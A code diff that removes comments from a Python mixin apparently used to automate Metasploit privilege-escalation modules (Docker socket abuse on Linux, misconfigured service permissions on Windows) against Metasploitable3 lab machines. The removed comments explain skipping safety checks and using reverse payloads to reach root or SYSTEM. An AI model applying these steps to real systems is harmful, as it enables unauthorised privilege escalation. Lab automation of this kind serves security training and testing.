@@ -108,13 +108,6 @@ class MsfModuleMixin:
         return self.get_session_id(result, rhost)
 
     def privesc_docker_daemon(self, rhost: str, session_id: Any) -> str | None:
-        # Local privesc via the docker socket (the session user is in the docker group;
-        # see vagrant/target/linux-up-down-script/up-docker.sh). Verified end to end on
-        # metasploitable3-ub1404:
-        #  - AutoCheck/ForceExploit: the module's docker-access and writable-dir probes
-        #    misfire through a plain shell session, so skip the check and force it;
-        #  - reverse x64 payload: the payload runs inside a container whose network
-        #    namespace blocks a bind listener, so it must dial back to the attacker.
         result = self.run_module(
                         module_type = 'exploit',
                         module_name = 'linux/local/docker_daemon_privilege_escalation',
@@ -126,14 +119,6 @@ class MsfModuleMixin:
         return self.get_session_id(result, rhost)
 
     def privesc_service_permissions(self, rhost: str, session_id: Any) -> str | None:
-        # Local privesc against the misconfigured LocalSystem service (provisioned by
-        # vagrant/target/windows-up-down-script/up-misconfiguredsvc.ps1). AGGRESSIVE scans
-        # every service for a reconfigurable one; a reverse payload is used because the
-        # service-spawned payload dials back to the attacker (self.lhost). Verified end to
-        # end on metasploitable3-win2k8: yields an 'nt authority\\system' session.
-        # AGGRESSIVE stays off so the module stops at the first reconfigurable service
-        # (MisconfiguredSvc) instead of enumerating every service (which is slow enough
-        # to time the call out).
         result = self.run_module(
                         module_type = 'exploit',
                         module_name = 'windows/local/service_permissions',
